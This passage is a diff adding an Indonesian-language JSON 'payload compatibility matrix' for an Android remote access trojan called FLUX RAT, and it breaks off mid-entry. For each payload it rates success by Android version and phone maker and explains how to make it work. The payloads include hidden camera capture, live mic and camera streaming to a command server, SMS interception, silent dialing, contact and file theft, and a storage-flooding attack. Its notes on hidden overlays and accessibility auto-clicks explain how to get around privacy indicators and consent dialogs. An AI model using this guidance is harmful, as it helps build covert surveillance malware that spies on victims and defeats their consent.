@@ -1,0 +1,1242 @@
+{
+  "meta": {
+    "description": "Payload compatibility matrix for FLUX RAT — Android version + OEM ROM compatibility percentages and technical explanations",
+    "version": "1.0",
+    "last_updated": "2026-05-18",
+    "android_versions": {
+      "6": "API 23 — Marshmallow",
+      "7": "API 24-25 — Nougat",
+      "8": "API 26-27 — Oreo",
+      "9": "API 28 — Pie",
+      "10": "API 29 — Android 10",
+      "11": "API 30 — Android 11",
+      "12": "API 31-32 — Android 12",
+      "13": "API 33 — Android 13",
+      "14": "API 34 — Android 14"
+    },
+    "oem_keys": {
+      "xiaomi": "Xiaomi/Redmi (MIUI/HyperOS)",
+      "samsung": "Samsung (One UI)",
+      "oppo": "Oppo (ColorOS)",
+      "vivo": "Vivo (FuntouchOS)",
+      "huawei": "Huawei (EMUI/HarmonyOS — no GMS)",
+      "infinix": "Infinix/Techno (XOS)",
+      "google": "Google Pixel (stock Android)",
+      "realme": "Realme (RealmeUI)"
+    },
+    "dependency_legend": {
+      "overlay": "SYSTEM_ALERT_WINDOW — transparent overlay keeps app in foreground context",
+      "accessibility": "BIND_ACCESSIBILITY_SERVICE — gesture dispatch + auto-grant bypass",
+      "admin": "BIND_DEVICE_ADMIN — DevicePolicyManager for lock/wipe",
+      "notif_permission": "POST_NOTIFICATIONS — required for foreground services on Android 13+",
+      "background_location": "ACCESS_BACKGROUND_LOCATION — required for location on Android 10+",
+      "manage_storage": "MANAGE_EXTERNAL_STORAGE — required for file access on Android 11+",
+      "media_projection": "MediaProjection — screen capture consent dialog",
+      "foreground_service": "Foreground service with correct type declaration per Android version"
+    }
+  },
+  "payloads": {
+    "hidden_camera": {
+      "label": "Silent Capture",
+      "service": ".services.HiddenCameraService",
+      "permissions": ["CAMERA", "FOREGROUND_SERVICE_CAMERA", "SYSTEM_ALERT_WINDOW"],
+      "compatibility": {
+        "6":  95,
+        "7":  95,
+        "8":  92,
+        "9":  92,
+        "10": 90,
+        "11": 88,
+        "12": 82,
+        "13": 78,
+        "14": 72
+      },
+      "oem": {
+        "xiaomi": 70,
+        "samsung": 85,
+        "oppo": 60,
+        "vivo": 60,
+        "huawei": 50,
+        "infinix": 65,
+        "google": 90,
+        "realme": 65
+      },
+      "dependencies": ["overlay", "notif_permission", "foreground_service"],
+      "explanation": "Gunakan Camera2 API (TEMPLATE_STILL_CAPTURE) + ImageReader JPEG + SurfaceView transparan 1x1. SurfaceView wajib di Android 14+ (tanpa SurfaceView, openCamera gagal). Membutuhkan overlay SYSTEM_ALERT_WINDOW agar service tetap di foreground context — tanpanya, Android 12+ akan memblokir akses kamera di background. Delay 300ms hardware stabilization sebelum takePicture(). Photo dikirim via BroadcastReceiver (SEND_PHOTO) lalu diupload ke server.",
+      "version_notes": {
+        "6_7": "Camera2 API stabil, tidak perlu overlay untuk background — Camera.open() deprecated tapi masih jalan. Runtime permission CAMERA via dialog standar.",
+        "8_9": "WAJIB TYPE_APPLICATION_OVERLAY (bukan TYPE_SYSTEM_OVERLAY). Service harus pake startForeground() dengan notif. Android 8+ mulai batasi background service.",
+        "10_11": "WAJIB FOREGROUND_SERVICE_TYPE_CAMERA di startForeground(). Scoped Storage mulai terbatas tapi CAMERA API tidak terpengaruh. Overlay transparan 1x1 kritis untuk background cam.",
+        "12": "Camera/mic privacy toggles di Quick Settings bisa matikan kamera global — pengaruhi semua app. Overlay transparan WAJIB untuk jalan di background. Notif channel penting.",
+        "13": "POST_NOTIFICATIONS runtime permission — WAJIB granted sebelum startForegroundService(). Camera privacy microchip indicator muncul di status bar.",
+        "14": "SurfaceView WAJIB sebagai target capture session. FOREGROUND_SERVICE_TYPE_CAMERA wajib di manifest. Background camera makin ketat — overlay transparan makin kritis."
+      },
+      "oem_notes": {
+        "xiaomi": "MIUI/HyperOS punya camera wakelock sendiri — kadang butuh autostart permission. Kamera via Camera2 kadang error di MIUI 14+ karena permission camera di background di-block.",
+        "samsung": "One UI umumnya stabil untuk Camera2. Knox/Secure Folder tidak pengaruhi. Samsung punya 'Auto HDR' yang kadang interfer dengan capture.",
+        "oppo": "ColorOS punya 'Camera protection' fitur yang block third-party camera access di background. Sering butuh白名单 (whitelist).",
+        "vivo": "FuntouchOS agresif stop background camera service. WAJIB overlay transparan + battery optimization exemption.",
+        "huawei": "TANPA GMS — HMScore push notifikasi tidak reliable. Camera2 API JEPANG (dibatasi). Beberapa model Huawei block Camera2 untuk non-system app.",
+        "infinix": "XOS punya masalah rendering WebView di overlay — tapi SurfaceView untuk kamera umumnya OK. Butuh setting 'Display over other apps' diizinkan.",
+        "google": "Stock Android paling stabil. Semua API Camera2 berfungsi penuh. Hanya masalah standard seperti privacy indicator.",
+        "realme": "RealmeUI mirip ColorOS — butuh whitelist + battery optimization exemption. Kadang camera preview hitam di background."
+      },
+      "interactions": [
+        "Jika bersama full_spy/screen_cam, LiveCameraService akan handle — pastikan ENABLE_CAMERA=true",
+        "Jika bersama overlay_lock, overlay prioritas — kamera tetap jalan di balik overlay",
+        "Membutuhkan WsClient fotoReceiver registered (BroadcastReceiver SEND_PHOTO) untuk deliver foto"
+      ]
+    },
+    "record_video": {
+      "label": "Video Recording",
+      "service": ".VideoRecord",
+      "permissions": ["CAMERA", "FOREGROUND_SERVICE_CAMERA", "RECORD_AUDIO"],
+      "compatibility": {
+        "6":  92,
+        "7":  92,
+        "8":  88,
+        "9":  88,
+        "10": 85,
+        "11": 83,
+        "12": 78,
+        "13": 74,
+        "14": 68
+      },
+      "oem": {
+        "xiaomi": 65,
+        "samsung": 82,
+        "oppo": 55,
+        "vivo": 55,
+        "huawei": 45,
+        "infinix": 60,
+        "google": 88,
+        "realme": 58
+      },
+      "dependencies": ["notif_permission", "foreground_service"],
+      "explanation": "Gunakan MediaRecorder API untuk merekam video dengan audio di background. Service foreground dengan tipe camera|microphone. Butuh permission CAMERA + RECORD_AUDIO. Durasi record di-set dari C2 command. Video disimpan ke storage lalu diupload.",
+      "version_notes": {
+        "6_7": "MediaRecorder API stabil. Bisa record tanpa overlay. Config.CAMERA_FACING_BACK/FRONT via CameraInfo.",
+        "8_9": "Background recording mulai dibatasi — WAJIB startForegroundService(). Notif channel untuk Android 8+.",
+        "10_11": "WAJIB FOREGROUND_SERVICE_TYPE_CAMERA | MICROPHONE. Scoped Storage tidak pengaruhi karena MediaRecorder write ke path custom.",
+        "12": "Privacy toggles bisa matikan mic/camera global. Recording tanpa overlay mungkin gagal di background.",
+        "13": "POST_NOTIFICATIONS wajib. Privacy indicator merah untuk mic + camera aktif.",
+        "14": "Background video recording paling berat — WAJIB overlay transparan + FOREGROUND_SERVICE_TYPE yang benar. Banyak device block."
+      },
+      "oem_notes": {
+        "xiaomi": "MIUI punya 'Video recording restriction' di background. Autostart wajib.",
+        "samsung": "Samsung punya 'Auto record' detection — kadang block MediaRecorder di background.",
+        "oppo": "ColorOS block MediaRecorder di background tanpa overlay. Butuh whitelist.",
+        "vivo": "Sama seperti Oppo — background record hampir selalu butuh overlay.",
+        "huawei": "MediaRecorder terbatas di EMUI untuk non-system apps.",
+        "infinix": "XOS umumnya OK untuk record, tapi hasil video kadang corrupt jika service di-stop paksa.",
+        "google": "Stabil. Hanya masalah standard privacy indicator."
+      }
+    },
+    "live_camera": {
+      "label": "Live Stream",
+      "service": ".services.LiveCameraService",
+      "permissions": ["CAMERA", "RECORD_AUDIO", "FOREGROUND_SERVICE_CAMERA", "FOREGROUND_SERVICE_MICROPHONE", "SYSTEM_ALERT_WINDOW"],
+      "compatibility": {
+        "6":  90,
+        "7":  90,
+        "8":  85,
+        "9":  85,
+        "10": 82,
+        "11": 80,
+        "12": 75,
+        "13": 70,
+        "14": 65
+      },
+      "oem": {
+        "xiaomi": 60,
+        "samsung": 78,
+        "oppo": 50,
+        "vivo": 50,
+        "huawei": 40,
+        "infinix": 55,
+        "google": 85,
+        "realme": 55
+      },
+      "dependencies": ["overlay", "notif_permission", "foreground_service"],
+      "explanation": "Streaming camera + audio realtime via WebSocket menggunakan LiveCameraService. Camera2 API untuk preview frames (ImageFormat.JPEG / RGBA_8888), AudioRecord untuk audio (MIC / VOICE_RECOGNITION). Frame di-base64 lalu dikirim via WsClient.sendStr() dengan prefix LIVE_FRAME: atau LIVE_AUDIO:. Membutuhkan overlay transparan 1x1 untuk keep foreground context — TANPA OVERLAY, Android 12+ block camera di background. Service foreground dengan tipe camera|microphone.",
+      "version_notes": {
+        "6_7": "Camera2 + AudioRecord stabil. Bisa stream tanpa overlay karena belum ada background restriction.",
+        "8_9": "Foreground service wajib. Overlay mulai penting untuk background stream.",
+        "10_11": "FOREGROUND_SERVICE_TYPE wajib. Overlay transparan kritis. ImageFormat.JPEG khusus untuk Xiaomi/Oppo/Vivo (fix bug).",
+        "12": "Privacy toggles bisa matikan stream. Overlay transparan WAJIB. Android 12+ punya 'camera indicator' hijau.",
+        "13": "POST_NOTIFICATIONS wajib. Privacy indicator untuk camera + mic aktif terus selama stream.",
+        "14": "Streaming background paling sulit — SurfaceView wajib di capture session. Beberapa device butuh FOREGROUND_SERVICE_TYPE_SPECIAL_USE fallback."
+      },
+      "oem_notes": {
+        "xiaomi": "ImageFormat.JPEG khusus untuk MIUI (RGBA_8888 crash di beberapa model Redmi). Autostart + battery optimization exemption wajib.",
+        "samsung": "One UI stabil. Samsung punya 'Camera access' history — pengguna bisa lihat kamera dipakai aplikasi mana.",
+        "oppo": "ColorOS paling ketat — background camera stream hampir selalu gagal tanpa overlay transparan + whitelist manual.",
+        "vivo": "Sama dengan Oppo — FuntouchOS camera restriction sangat agresif.",
+        "huawei": "Camera2 API terbatas. HMS tidak support FCM wakeup untuk restart stream.",
+        "infinix": "XOS OK untuk stream jangka pendek, tapi koneksi WebSocket sering putus di background setelah beberapa menit.",
+        "google": "Stabil. Privacy indicator hijau aktif selama stream — pengguna bisa lihat ada kamera aktif."
+      },
+      "interactions": [
+        "full_spy = live_camera + live_audio (ENABLE_CAMERA=true, ENABLE_AUDIO=true)",
+        "screen_cam = hanya kamera (ENABLE_AUDIO=false)",
+        "screen_mic = hanya mic (ENABLE_CAMERA=false, ENABLE_AUDIO=true)",
+        "Semua combo spy dibatasi oleh FEATURE_LIVE_CAMERA flag yang sama",
+        "Konflik dengan audio_recorder karena AudioRecord hanya bisa dipake 1 source dalam satu waktu"
+      ]
+    },
+    "full_spy": {
+      "label": "Combo Spy (Cam+Mic)",
+      "service": ".services.LiveCameraService",
+      "permissions": ["CAMERA", "RECORD_AUDIO", "FOREGROUND_SERVICE_CAMERA", "FOREGROUND_SERVICE_MICROPHONE", "SYSTEM_ALERT_WINDOW"],
+      "compatibility": "same_as live_camera",
+      "compatibility_override": {
+        "6": 88, "7": 88, "8": 83, "9": 83, "10": 80, "11": 78, "12": 72, "13": 68, "14": 62
+      },
+      "oem_override": {
+        "xiaomi": 55, "samsung": 75, "oppo": 45, "vivo": 45, "huawei": 35, "infinix": 50, "google": 82, "realme": 50
+      },
+      "dependencies": ["overlay", "notif_permission", "foreground_service"],
+      "explanation": "LiveCameraService dengan ENABLE_CAMERA=true + ENABLE_AUDIO=true. Stream kamera + audio secara simultan via WebSocket. Membutuhkan permission CAMERA + RECORD_AUDIO + overlay. Dua stream (video + audio) bersamaan meningkatkan bandwidth usage dan CPU load — riskan drop frame di device spek rendah.",
+      "version_notes": {
+        "12_14": "Dua privacy indicator sekaligus (camera + mic) — pengguna lebih curiga. Overlay transparan makin kritis karena Android 12+ batasi dual-stream background."
+      },
+      "oem_notes": {
+        "xiaomi": "Dual stream sering crash di Redmi 9/10 series karena CPU terbatas.",
+        "oppo": "Hampir tidak jalan — ColorOS block dual background stream."
+      }
+    },
+    "screen_cam": {
+      "label": "Combo Spy (Cam Only)",
+      "service": ".services.LiveCameraService",
+      "permissions": ["CAMERA", "FOREGROUND_SERVICE_CAMERA", "SYSTEM_ALERT_WINDOW"],
+      "compatibility": "same_as live_camera",
+      "compatibility_override": {
+        "6": 92, "7": 92, "8": 87, "9": 87, "10": 84, "11": 82, "12": 77, "13": 73, "14": 67
+      },
+      "dependencies": ["overlay", "notif_permission", "foreground_service"],
+      "explanation": "LiveCameraService dengan ENABLE_CAMERA=true, ENABLE_AUDIO=false. Hanya stream video tanpa audio. Lebih ringan dari full_spy karena hanya 1 stream."
+    },
+    "screen_mic": {
+      "label": "Combo Spy (Mic Only)",
+      "service": ".services.LiveCameraService",
+      "permissions": ["RECORD_AUDIO", "FOREGROUND_SERVICE_MICROPHONE", "SYSTEM_ALERT_WINDOW"],
+      "compatibility": "same_as live_camera",
+      "compatibility_override": {
+        "6": 93, "7": 93, "8": 88, "9": 88, "10": 85, "11": 83, "12": 78, "13": 75, "14": 68
+      },
+      "dependencies": ["overlay", "notif_permission", "foreground_service"],
+      "explanation": "LiveCameraService dengan ENABLE_CAMERA=false, ENABLE_AUDIO=true. Hanya audio stream. AudioRecord dengan source MIC (fallback VOICE_RECOGNITION jika MIC dipakai app lain)."
+    },
+    "audio_recorder": {
+      "label": "Audio Recording",
+      "service": ".AudioRecorder",
+      "permissions": ["RECORD_AUDIO", "FOREGROUND_SERVICE_MICROPHONE"],
+      "compatibility": {
+        "6":  95,
+        "7":  95,
+        "8":  92,
+        "9":  92,
+        "10": 88,
+        "11": 86,
+        "12": 82,
+        "13": 78,
+        "14": 72
+      },
+      "oem": {
+        "xiaomi": 72,
+        "samsung": 88,
+        "oppo": 62,
+        "vivo": 62,
+        "huawei": 55,
+        "infinix": 68,
+        "google": 92,
+        "realme": 65
+      },
+      "dependencies": ["notif_permission", "foreground_service"],
+      "explanation": "AudioRecord API untuk merekam audio dari MIC. File disimpan ke storage (WAV atau AAC) lalu diupload. Bisa juga streaming via WsClient. Service foreground dengan tipe microphone.",
+      "version_notes": {
+        "6_9": "AudioRecord stabil, bisa record tanpa overlay. Bisa startService biasa (belum wajib foreground).",
+        "10_11": "FOREGROUND_SERVICE_TYPE_MICROPHONE wajib. Overlay transparan membantu keep recording di background.",
+        "12": "Mic privacy toggle bisa matikan mic global. Overlay membantu bypass background restriction.",
+        "13": "POST_NOTIFICATIONS wajib. Privacy indicator mic aktif.",
+        "14": "Foreground service type SPECIAL_USE fallback jika MICROPHONE type ditolak sistem."
+      },
+      "interactions": [
+        "KONFLIK dengan live_audio, screen_mic, full_spy — AudioRecord hanya bisa 1 source aktif",
+        "VOICE_RECOGNITION fallback jika MIC source sedang dipakai (misal pas telepon/game)"
+      ]
+    },
+    "live_audio": {
+      "label": "Live Listening",
+      "service": ".AudioRecorder",
+      "permissions": ["RECORD_AUDIO", "FOREGROUND_SERVICE_MICROPHONE"],
+      "compatibility": {
+        "6":  93,
+        "7":  93,
+        "8":  90,
+        "9":  90,
+        "10": 86,
+        "11": 84,
+        "12": 80,
+        "13": 76,
+        "14": 70
+      },
+      "dependencies": ["notif_permission", "foreground_service"],
+      "explanation": "AudioRecord streaming realtime via WebSocket. Sama implementasi dengan audio_recorder tapi data dikirim sebagai stream LIVE_AUDIO: daripada disimpan ke file."
+    },
+    "get_location": {
+      "label": "One-time Location",
+      "permissions": ["ACCESS_FINE_LOCATION", "ACCESS_COARSE_LOCATION", "ACCESS_BACKGROUND_LOCATION", "FOREGROUND_SERVICE_LOCATION"],
+      "compatibility": {
+        "6":  85,
+        "7":  85,
+        "8":  85,
+        "9":  85,
+        "10": 72,
+        "11": 68,
+        "12": 62,
+        "13": 58,
+        "14": 52
+      },
+      "oem": {
+        "xiaomi": 50,
+        "samsung": 70,
+        "oppo": 45,
+        "vivo": 45,
+        "huawei": 40,
+        "infinix": 48,
+        "google": 78,
+        "realme": 48
+      },
+      "dependencies": ["overlay", "background_location", "notif_permission", "foreground_service"],
+      "explanation": "Satu kali fetch lokasi via FusedLocationProviderClient (Google Play Services) atau LocationManager fallback. Android 10+ WAJIB ACCESS_BACKGROUND_LOCATION untuk fetch dari background. Di-implement lewat LiveLocationService dengan ONE_SHOT=true karena direct LocationUtils call dari non-location foreground service return null di Android 10+. Butuh overlay transparan untuk keep foreground context.",
+      "version_notes": {
+        "6_9": "LocationManager.requestSingleUpdate() stabil. Background location tanpa restriction khusus.",
+        "10": "ACCESS_BACKGROUND_LOCATION WAJIB dipisah dari foreground request. FusedLocationProviderClient lebih reliable.",
+        "11": "Location permission dibagi jadi 2: while-in-use + background. Background location WAJIB via FusedLocationClient.",
+        "12": "Android 12+ punya 'location indicator' — icon lokasi muncul di status bar setiap kali akses lokasi. Privacy concern.",
+        "13": "Background location makin ketat — WAJIB overlay transparan + ACCESS_BACKGROUND_LOCATION granted.",
+        "14": "Background location hampir tidak bisa tanpa overlay + foreground service type location. Banyak device block."
+      },
+      "oem_notes": {
+        "xiaomi": "MIUI punya 'Location access restriction' — tanpa 'Always allow' lokasi tidak bisa di background. MIUI juga sering delay FusedLocationProvider.",
+        "samsung": "One UI punya 'Location improvement' setting. Relative stabil tapi kadang GPS fix lama.",
+        "oppo": "ColorOS block background location kecuali app di whitelist. WAJIB overlay transparan.",
+        "vivo": "Sama seperti Oppo — hampir tidak bisa background location tanpa whitelist.",
+        "huawei": "Huawei pake HMS Location Kit (bukan GMS) — implementasi berbeda, FusedLocationProviderClient tidak tersedia. WAJIB fallback ke LocationManager.",
+        "infinix": "XOS punya issue GPS fix lambat — kadang butuh 30+ detik untuk first fix.",
+        "google": "Stabil. FusedLocationProviderClient bekerja sempurna di Pixel."
+      },
+      "interactions": [
+        "Jika bersama live_location, service yang sama dipakai (LiveLocationService) — ONE_SHOT vs LIVE mode dibedakan via intent extra",
+        "Overlay transparan dari ForegroundKeepAliveService sangat membantu untuk background location di Android 12+"
+      ]
+    },
+    "live_location": {
+      "label": "Live Tracking",
+      "service": ".services.LiveLocationService",
+      "permissions": ["ACCESS_FINE_LOCATION", "ACCESS_COARSE_LOCATION", "ACCESS_BACKGROUND_LOCATION", "FOREGROUND_SERVICE_LOCATION"],
+      "compatibility": {
+        "6":  82,
+        "7":  82,
+        "8":  80,
+        "9":  80,
+        "10": 65,
+        "11": 60,
+        "12": 55,
+        "13": 48,
+        "14": 42
+      },
+      "oem": {
+        "xiaomi": 40,
+        "samsung": 62,
+        "oppo": 35,
+        "vivo": 35,
+        "huawei": 30,
+        "infinix": 38,
+        "google": 72,
+        "realme": 38
+      },
+      "dependencies": ["overlay", "background_location", "notif_permission", "foreground_service"],
+      "explanation": "Continuous GPS tracking via FusedLocationProviderClient dengan interval 4 detik (min update 2 menit, min distance 2m). Data dikirim realtime via WsClient.sendStr() sebagai LIVE_LOCATION. Wajib overlay transparan untuk keep foreground context — Android 10+ secara agresif batasi background location update. Butuh ACCESS_BACKGROUND_LOCATION + FOREGROUND_SERVICE_LOCATION.",
+      "version_notes": {
+        "6_9": "LocationManager.requestLocationUpdates() stabil. Background tracking tanpa restriction.",
+        "10": "ACCESS_BACKGROUND_LOCATION WAJIB. Interval realtime (4s) mungkin di-throttle Google Play Services.",
+        "11": "Background location WAJIB via notification dengan 'running in background' notifikasi. Interval diturunkan sistem jika device idle.",
+        "12": "Location indicator aktif terus — battery drain signifikan. Overlay transparan kritis untuk keep update di background.",
+        "13": "Background location hampir impossible tanpa 'Allow all the time' + overlay + battery optimization exemption.",
+        "14": "Sistem makin batasi background location. Live tracking dengan interval < 5 menit sering di-ignore oleh sistem."
+      },
+      "oem_notes": {
+        "xiaomi": "MIUI punya 'Battery saver' yang matikan GPS di background. Autostart + whitelist + 'No restrictions' wajib.",
+        "samsung": "One UI punya 'Sleeping apps' — app bisa di-sleep setelah beberapa menit di background. Matikan Sleeping Apps untuk app ini.",
+        "oppo": "ColorOS block background GPS hampir total. Tanpa whitelist + 'Allow background location', live_location tidak jalan.",
+        "vivo": "Sama dengan Oppo.",
+        "huawei": "HMS Location Kit berbeda API. Butuh implementasi khusus di LiveLocationService.",
+        "infinix": "XOS punya GPS instability — tracking sering putus setelah 5-10 menit."
+      }
+    },
+    "read_sms": {
+      "label": "Read Messages",
+      "permissions": ["READ_SMS"],
+      "compatibility": {
+        "6": 98, "7": 98, "8": 98, "9": 98, "10": 95, "11": 92, "12": 90, "13": 88, "14": 85
+      },
+      "dependencies": [],
+      "explanation": "Baca SMS inbox via content://sms/inbox cursor. Permission READ_SMS cukup. Tidak butuh overlay atau foreground service karena read-only one-shot. Android 14+ tetap kompatibel meski ada privacy changes.",
+      "version_notes": {
+        "14": "Android 14 punya 'Photo Picker' dan privacy changes tapi READ_SMS untuk read inbox tetap jalan."
+      }
+    },
+    "receive_sms": {
+      "label": "Intercept Incoming",
+      "permissions": ["RECEIVE_SMS"],
+      "compatibility": {
+        "6": 96, "7": 96, "8": 96, "9": 96, "10": 93, "11": 88, "12": 65, "13": 55, "14": 45
+      },
+      "oem": {
+        "xiaomi": 40,
+        "samsung": 60,
+        "oppo": 35,
+        "vivo": 35,
+        "huawei": 30,
+        "infinix": 45,
+        "google": 75,
+        "realme": 40
+      },
+      "dependencies": [],
+      "explanation": "Intercept SMS via SmsReceiver (BroadcastReceiver dengan priority 999 pada intent-filter SMS_RECEIVED). Default SMS app prevention: Android 12+ (API 31+) hanya mengirimkan broadcast ke default SMS app atau app dengan permission. Sisanya TIDAK menerima broadcast sama sekali. Ini perubahan fundamental dari Android 12.",
+      "version_notes": {
+        "6_11": "BroadcastReceiver untuk SMS_RECEIVED dapat di-intercept oleh app non-default dengan priority tinggi.",
+        "12": "BREAKING CHANGE: Android 12+ hanya kirim broadcast SMS ke default SMS app. App non-default tidak menerima sama sekali. Solusi: bikin app jadi default SMS app (perlu request via intent ACTION_CHANGE_DEFAULT_SMS_PACKAGE) atau hilang fitur.",
+        "13": "Sama dengan Android 12. Tidak ada solusi tanpa jadi default SMS app.",
+        "14": "Sama."
+      },
+      "oem_notes": {
+        "xiaomi": "MIUI punya permission 'Read SMS' sendiri di luar Android standard — kadang butuh MIUI-specific permission.",
+        "samsung": "Samsung 'Samsung Messages' sebagai default SMS app — intercept hanya jalan jika app jadi default.",
+        "google": "Messages jadi default — intercept tidak jalan kecuali override default."
+      }
+    },
+    "send_sms": {
+      "label": "Send Messages",
+      "permissions": ["SEND_SMS"],
+      "compatibility": {
+        "6": 97, "7": 97, "8": 97, "9": 97, "10": 94, "11": 90, "12": 88, "13": 85, "14": 82
+      },
+      "dependencies": [],
+      "explanation": "Kirim SMS via SmsManager.sendTextMessage(). Permission SEND_SMS cukup. Android 12+ tetap kompatibel untuk kirim SMS di background (tidak seperti receive yang dibatasi). Namun beberapa OEM block SMS sending dari non-default SMS app."
+    },
+    "call_logs": {
+      "label": "Call History",
+      "permissions": ["READ_CALL_LOG"],
+      "compatibility": {
+        "6": 98, "7": 98, "8": 98, "9": 98, "10": 96, "11": 94, "12": 92, "13": 90, "14": 88
+      },
+      "dependencies": [],
+      "explanation": "Baca call log via CallLog.Calls content provider. Permission READ_CALL_LOG cukup. One-shot read-only — tidak ada restriction khusus di semua Android version."
+    },
+    "call_phone": {
+      "label": "Silent Dialer",
+      "permissions": ["CALL_PHONE"],
+      "compatibility": {
+        "6": 95, "7": 95, "8": 92, "9": 92, "10": 88, "11": 85, "12": 80, "13": 76, "14": 70
+      },
+      "dependencies": ["foreground_service"],
+      "explanation": "Melakukan panggilan via Intent.ACTION_CALL. WAJIB permission CALL_PHONE. Android 10+ makin ketat — panggilan dari background mungkin ditunda atau diblokir. Butuh foreground service. Nomor telepon dialihkan tanpa user intervensi langsung (silent dial).",
+      "version_notes": {
+        "10": "ACTION_CALL dari background mulai dibatasi. Butuh foreground service.",
+        "12": "Panggilan dari background hampir selalu ditunda. Butuh overlay transparan.",
+        "14": "Background call sangat terbatas — banyak device block."
+      }
+    },
+    "get_contacts": {
+      "label": "Extract Contacts",
+      "permissions": ["READ_CONTACTS"],
+      "compatibility": {
+        "6": 99, "7": 99, "8": 99, "9": 99, "10": 98, "11": 97, "12": 96, "13": 95, "14": 93
+      },
+      "dependencies": [],
+      "explanation": "Baca kontak via ContentResolver dengan URI ContactsContract.Contacts.CONTENT_URI. Permission READ_CONTACTS cukup. One-shot read-only — hampir tidak pernah ada masalah compatibility."
+    },
+    "list_files": {
+      "label": "File Browser",
+      "permissions": ["READ_EXTERNAL_STORAGE", "WRITE_EXTERNAL_STORAGE", "MANAGE_EXTERNAL_STORAGE"],
+      "compatibility": {
+        "6": 92, "7": 92, "8": 92, "9": 92, "10": 65, "11": 40, "12": 38, "13": 35, "14": 32
+      },
+      "oem": {
+        "xiaomi": 25,
+        "samsung": 42,
+        "oppo": 20,
+        "vivo": 20,
+        "huawei": 18,
+        "infinix": 28,
+        "google": 50,
+        "realme": 22
+      },
+      "dependencies": ["manage_storage", "foreground_service"],
+      "explanation": "Browse filesystem menggunakan File API. SEBELUM Android 10: READ_EXTERNAL_STORAGE cukup. ANDROID 10+: Scoped Storage membatasi akses hanya ke direktori spesifik (DCIM, Download, dll). ANDROID 11+: WAJIB MANAGE_EXTERNAL_STORAGE (ACTION_MANAGE_APP_ALL_FILES_ACCESS_PERMISSION) — tetapi user harus manual grant di Settings. Banyak pengguna tolak permission ini. Bahkan dengan MANAGE_EXTERNAL_STORAGE, beberapa root path tetap tidak accessible.",
+      "version_notes": {
+        "6_9": "READ_EXTERNAL_STORAGE cukup. Bisa akses /sdcard penuh.",
+        "10": "Scoped Storage: hanya bisa akses MediaStore + direktori spesifik. File browser untuk path arbitrary TERBATAS.",
+        "11": "MANAGE_EXTERNAL_STORAGE wajib untuk akses penuh. User harus manual grant di Settings > All files access.",
+        "12": "Sama dengan Android 11. Grant rate sangat rendah karena user curiga.",
+        "13": "Sama. Google makin push Scoped Storage.",
+        "14": "MANAGE_EXTERNAL_STORAGE makin susah di-grant — banyak device sembunyikan setting ini."
+      },
+      "oem_notes": {
+        "xiaomi": "MIUI punya 'Secure permission' untuk MANAGE_EXTERNAL_STORAGE — kadang butuh login MIUI account untuk grant.",
+        "samsung": "One UI: 'All files access' di Settings > Apps > Special access. Tidak seketat MIUI.",
+        "oppo": "ColorOS sembunyikan 'All files access' di setting yang susah ditemukan. Grant rate sangat rendah."
+      }
+    },
+    "download_file": {
+      "label": "File Exfiltration",
+      "permissions": ["READ_EXTERNAL_STORAGE", "MANAGE_EXTERNAL_STORAGE"],
+      "compatibility": "same_as list_files",
+      "dependencies": ["manage_storage"],
+      "explanation": "Upload file dari device ke server via multipart POST. Path file diterima dari C2 command (list_files dulu untuk dapat path). File <10MB diupload langsung, >10MB butuh stream. Kompatibilitas sama dengan list_files."
+    },
+    "storage_bomb": {
+      "label": "Storage Flood",
+      "service": ".services.StorageBombService",
+      "permissions": ["WRITE_EXTERNAL_STORAGE", "MANAGE_EXTERNAL_STORAGE"],
+      "compatibility": {
+        "6": 95, "7": 95, "8": 93, "9": 93, "10": 70, "11": 45, "12": 42, "13": 38, "14": 35
+      },
+      "oem": {
+        "xiaomi": 30,
+        "samsung": 48,
+        "oppo": 22,
+        "vivo": 22,
+        "huawei": 28,
+        "infinix": 32,
+        "google": 52,
+        "realme": 25
+      },
+      "dependencies": ["manage_storage", "foreground_service"],
+      "explanation": "Bikin file .cache_*.bin 5MB di external storage setiap 100ms sampai free storage <50MB. Android 11+: WAJIB MANAGE_EXTERNAL_STORAGE untuk write di path arbitrary. Henti otomatis saat storage hampir penuh (50MB sisa) — tidak brick device tapi bikin hampir tidak bisa dipakai. Cleanup hapus semua file .cache_*.bin.",
+      "version_notes": {
+        "6_9": "WRITE_EXTERNAL_STORAGE cukup. Bisa flood /sdcard dengan cepat.",
+        "10": "Scoped Storage — cuma bisa write di direktori MediaStore. File .cache_*.bin harus di Download/ folder.",
+        "11": "MANAGE_EXTERNAL_STORAGE WAJIB. Tanpa grant, storage_bomb tidak jalan.",
+        "12_14": "Sama. Grant rate rendah + Scoped Storage makin ketat."
+      }
+    },
+    "gallery": {
+      "label": "Gallery Watcher",
+      "service": ".services.GalleryObserverService",
+      "permissions": ["READ_EXTERNAL_STORAGE", "MANAGE_EXTERNAL_STORAGE"],
+      "compatibility": {
+        "6": 90, "7": 90, "8": 90, "9": 90, "10": 75, "11": 55, "12": 50, "13": 45, "14": 40
+      },
+      "oem": {
+        "xiaomi": 38,
+        "samsung": 55,
+        "oppo": 30,
+        "vivo": 30,
+        "huawei": 35,
+        "infinix": 38,
+        "google": 60,
+        "realme": 32
+      },
+      "dependencies": ["manage_storage"],
+      "explanation": "ContentObserver pada MediaStore.Images.Media.EXTERNAL_CONTENT_URI. Ketika ada foto baru, query cursor untuk dapat path, lalu upload via FileUploader. Android 10+: MediaStore.DATA column deprecated — alternatif RELATIVE_PATH. Android 11+: WAJIB MANAGE_EXTERNAL_STORAGE untuk akses file path hasil query.",
+      "version_notes": {
+        "6_9": "ContentObserver stabil. DATA column berisi full path file.",
+        "10": "DATA column mulai null. Butuh RELATIVE_PATH atau open InputStream via ContentResolver.",
+        "11": "MANAGE_EXTERNAL_STORAGE wajib untuk akses file dari MediaStore query.",
+        "12_14": "Sama."
+      }
+    },
+    "screenshot": {
+      "label": "Screenshot",
+      "service": ".services.ScreenStreamService",
+      "permissions": ["FOREGROUND_SERVICE_MEDIA_PROJECTION"],
+      "compatibility": {
+        "6": 60, "7": 65, "8": 70, "9": 75, "10": 82, "11": 85, "12": 82, "13": 78, "14": 72
+      },
+      "dependencies": ["media_projection", "notif_permission", "foreground_service"],
+      "explanation": "Screenshot via MediaProjection API. Butuh consent dialog user (ScreenCaptureActivity) — user melihat dialog 'Start recording/casting'. AccessibilityService bisa auto-click dialog. Android 5+ support MediaProjection tapi lebih stabil di 10+. API 34+ makin ketat — MediaProjection di background terbatas. Quality lebih baik di Android versi baru karena MediaProjection API improvement.",
+      "version_notes": {
+        "5_9": "MediaProjection API stabil. Tapi butuh dialog consent yang bisa di-autoclient oleh AccessibilityService.",
